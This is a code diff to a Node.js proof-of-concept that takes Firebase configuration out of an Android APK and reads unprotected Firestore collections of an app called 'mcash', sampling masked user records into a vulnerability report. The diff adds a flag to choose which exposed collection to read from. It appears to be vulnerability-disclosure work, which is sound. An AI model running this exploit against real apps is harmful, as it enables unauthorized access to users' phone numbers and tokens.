@@ -28,6 +28,11 @@
 //   node apk-to-firestore-poc.mjs --attack --test-number=09170000000
 //   node apk-to-firestore-poc.mjs --show-config   (reveal full values)
 //   node apk-to-firestore-poc.mjs --keep          (keep the unzipped dir)
+//   node apk-to-firestore-poc.mjs --attack --sample=25 --collection=mcashUserPushTokensv2
+//        --sample=N          : print up to N (max 25) masked sample records
+//        --collection=<name> : which exposed collection the sample reads from
+//                              (default deviceLoginActivitiesv2); columns adapt
+//                              to the fields that collection actually has
 
 import { execFileSync } from 'node:child_process';
 import { mkdtempSync, rmSync, readdirSync, readFileSync, statSync, existsSync, writeFileSync, mkdirSync } from 'node:fs';
@@ -53,17 +58,14 @@ function discoverApk() {
     found = readdirSync(APKS_DIR)
       .filter((n) => n.toLowerCase().endsWith('.apk'))
       .map((n) => join(APKS_DIR, n))
-      .sort();
+      .map((p) => ({ p, mtime: statSync(p).mtimeMs }))
+      .sort((a, b) => b.mtime - a.mtime); // newest first
   } catch { /* apks/ may not exist yet */ }
   if (found.length === 0) return null;
-  if (found.length > 1) {
-    console.error(`Multiple APKs in ${APKS_DIR}:`);
-    for (const f of found) console.error(`  - ${f}`);
-    console.error('Pick one with --apk=/path/to/app.apk');
-    process.exit(2);
-  }
-  console.log(`Using APK from apks/: ${found[0]}`);
-  return found[0];
+  const pick = found[0].p;
+  if (found.length > 1) console.log(`Found ${found.length} APKs in apks/ — using the most recent.`);
+  console.log(`Using APK from apks/: ${pick}`);
+  return pick;
 }
 const APK = discoverApk();
 const ATTACK = !!args.attack;
@@ -74,6 +76,10 @@ const TEST_NUMBER = String(args['test-number'] || '09000000000');
 // --sample=N : list N sample records (masked) + a server-side total count.
 // Capped at 25 — this is a proof-of-scale, not a data export.
 const SAMPLE = args.sample ? Math.min(parseInt(args.sample, 10) || 20, 25) : 0;
+// --collection=<name> : which exposed collection the --sample table reads from.
+// Default is authRequests — the large, currently list-exposed collection. Run
+// apk-exposed-collections.mjs to see the full list of readable collections.
+const SAMPLE_COLL = String(args.collection || 'authRequests');
 
 if (!APK || !existsSync(APK)) {
   console.error('No APK found. Drop a build into ./apks or pass --apk=/path/to/app.apk');
@@ -119,7 +125,7 @@ function printGrid(title, headers, rows) {
 
 // Append the sample table + count to the newest report file.
 let LAST_REPORT = null;
-function appendSampleToReport(projectId, total, shown, rows) {
+function appendSampleToReport(projectId, collName, total, shown, headers, rows) {
   try {
     if (!LAST_REPORT) {
       const here = pathDirname(toPath(import.meta.url));
@@ -127,10 +133,12 @@ function appendSampleToReport(projectId, total, shown, rows) {
       LAST_REPORT = join(dir, `poc-report-${new Date().toISOString().replace(/[:.]/g, '-')}.md`);
       writeFileSync(LAST_REPORT, `# mcash — Firestore data-exposure PoC\n\n**Severity:** Critical  **Environment:** QA (\`${projectId}\`)  **Date:** ${new Date().toISOString()}\n`);
     }
-    const md = `\n## Scale of exposure\n\nTotal records readable by an unauthenticated outsider: **${total}**. ` +
-      `Sample of ${shown} distinct real users (masked):\n\n` +
-      '| # | mobileNumber | pushToken | device / platform |\n|---|---|---|---|\n' +
-      rows.map((r) => `| ${r[0]} | \`${r[1]}\` | \`${r[2]}\` | ${r[3]} |`).join('\n') + '\n';
+    const headerRow = '| ' + headers.join(' | ') + ' |';
+    const sepRow = '|' + headers.map(() => '---').join('|') + '|';
+    const md = `\n## Scale of exposure — \`${collName}\`\n\nTotal records readable by an unauthenticated outsider: **${total}**. ` +
+      `Sample of ${shown} records (masked):\n\n` +
+      headerRow + '\n' + sepRow + '\n' +
+      rows.map((r) => '| ' + r.map((c) => `\`${c}\``).join(' | ') + ' |').join('\n') + '\n';
     writeFileSync(LAST_REPORT, md, { flag: 'a' });
     console.log(`  \x1b[2mSample appended to: ${LAST_REPORT}\x1b[0m`);
   } catch { /* ignore */ }
@@ -308,19 +316,43 @@ try {
     }
 
     // --sample=N : prove scale with N distinct (masked) records + a true count.
+    // --collection=<name> : which exposed collection to sample (default below).
+    // Columns are built from the fields that collection actually has, so there
+    // are no "undefined" columns when a collection lacks pushToken/device.
     if (SAMPLE > 0) {
-      const maskNum = (s) => { s = String(s ?? ''); return s.length <= 6 ? s : s.slice(0, 4) + '***' + s.slice(-2); };
-      const maskTok = (s) => { s = String(s ?? ''); const i = s.indexOf('['); return i > 0 ? s.slice(0, i + 4) + '…masked…]' : s.slice(0, 6) + '…'; };
-      const snapN = await getDocs(query(collection(db, 'deviceLoginActivitiesv2')));
-      let total = snapN.size;
-      try { total = (await getCountFromServer(collection(db, 'deviceLoginActivitiesv2'))).data().count; } catch { /* count may be unavailable */ }
-      const sampleRows = snapN.docs.map((dd, i) => {
-        const x = dd.data();
-        return [String(i + 1), dd.id, x.pushToken, [x.deviceModel, x.platform].filter(Boolean).join(' / ')];
-      });
-      printGrid(`${snapN.size} distinct real user records (masked) — total exposed: ${total}`,
-        ['#', 'mobileNumber', 'pushToken', 'device / platform'], sampleRows);
-      appendSampleToReport(projectId, total, snapN.size, sampleRows);
+      const maskVal = (v) => {
+        if (v == null) return '';
+        const s = typeof v === 'object' ? JSON.stringify(v) : String(v);
+        if (SHOW) return s;
+        return s.length <= 6 ? (s[0] || '') + '***' : s.slice(0, 4) + '***' + s.slice(-2);
+      };
+      try {
+        const snapN = await getDocs(query(collection(db, SAMPLE_COLL), limit(SAMPLE)));
+        let total = snapN.size;
+        try { total = (await getCountFromServer(collection(db, SAMPLE_COLL))).data().count; } catch { /* count may be unavailable */ }
+
+        // Discover columns from the sampled docs (first 5 distinct fields).
+        const fieldSet = [];
+        for (const dd of snapN.docs) for (const k of Object.keys(dd.data())) if (!fieldSet.includes(k)) fieldSet.push(k);
+        const cols = fieldSet.slice(0, 5);
+        const headers = ['#', 'docId', ...cols];
+        const sampleRows = snapN.docs.map((dd, i) => {
+          const x = dd.data();
+          return [String(i + 1), maskVal(dd.id), ...cols.map((k) => maskVal(x[k]))];
+        });
+        if (sampleRows.length === 0) {
+          console.log(`\n  (collection "${SAMPLE_COLL}" is readable but empty — nothing to sample)`);
+        } else {
+          printGrid(`${snapN.size} ${SAMPLE_COLL} records (masked) — total exposed: ${total}`, headers, sampleRows);
+          appendSampleToReport(projectId, SAMPLE_COLL, total, snapN.size, headers, sampleRows);
+        }
+      } catch (e) {
+        if (denied(e)) {
+          console.log(`\n  \x1b[33m--sample: "${SAMPLE_COLL}" is not list-readable for this account.\x1b[0m`);
+          console.log('  Pick an exposed one with --collection=<name> (run apk-exposed-collections.mjs to list them),');
+          console.log('  e.g. --collection=mcashUserPushTokensv2  or  --collection=authRequests');
+        } else { throw e; }
+      }
     }
   } catch (e) { if (denied(e)) SAFE('LIST mcashUserPushTokensv2 denied'); else throw e; }
 
